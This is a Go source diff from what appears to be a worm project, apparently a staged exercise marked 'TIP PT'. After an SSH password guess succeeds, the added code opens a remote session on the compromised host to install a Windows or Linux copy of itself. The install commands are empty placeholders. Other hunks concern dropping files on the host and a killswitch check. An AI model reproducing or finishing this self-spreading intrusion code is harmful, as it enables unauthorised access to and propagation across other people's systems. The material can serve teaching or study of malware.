@@ -153,12 +153,50 @@ func testSSHAuth(url, username, password string, doneChan chan bool) {
 		HostKeyCallback: ssh.InsecureIgnoreHostKey(),
 	}
 
-	_, err := ssh.Dial("tcp", url, sshConfig)
+	sshClient, err := ssh.Dial("tcp", url, sshConfig)
 	if err != nil {
 		log.Println(err)
 	} else {
 		log.Println("Success!\nUser: %s\nPassword: %s\n", username,
 			password)
+
+		//TIP PT 3. Duplication + Send
+		// Send self over
+		// We are going to check if we are Windows or Linux before sending self over
+		if checkIfWindowsOS() || checkIfWindowsPath() {
+			// Install Windows exe
+			session, err := sshClient.NewSession()
+			if err != nil {
+				log.Fatal("Failed to create session: ", err)
+			}
+			defer session.Close()
+
+			// Pipe the session output directly to standard output
+			// Thanks to the convenience of writer interface
+			session.Stdout = os.Stdout
+
+			err = session.Run("")
+			if err != nil {
+				log.Fatal("Error executing command. ", err)
+			}
+		} else {
+			// Install Linux exe
+			session, err := sshClient.NewSession()
+			if err != nil {
+				log.Fatal("Failed to create session: ", err)
+			}
+			defer session.Close()
+
+			// Pipe the session output directly to standard output
+			// Thanks to the convenience of writer interface
+			session.Stdout = os.Stdout
+
+			err = session.Run("")
+			if err != nil {
+				log.Fatal("Error executing command. ", err)
+			}
+		}
+
 		os.Exit(0)
 	}
 
@@ -236,7 +274,7 @@ func main() {
 			var greetings = "Greetings from,\nEdenic Knight of the Black Sun"
 			var wuzHere = "Wrote bytes to here\nKnight wuz here"
 
-			//TIP PT 1. Create + Drop file (test)
+			//TIP PT 4b. Modify + Drop files
 			if checkIfWindowsOS() || checkIfWindowsPath() {
 				log.Println("Are we Windows?")
 				// We go Windows
@@ -347,14 +385,10 @@ func main() {
 				}
 			}
 
-			//TIP PT 3. Duplication + Send
-			// Send self over
 		} else {
 			log.Println("Proceed does not exist")
 		}
 	} else {
 		log.Println("Killswitch does exist")
 	}
-
-	//TIP PT 4b. Modify + Drop files
 }
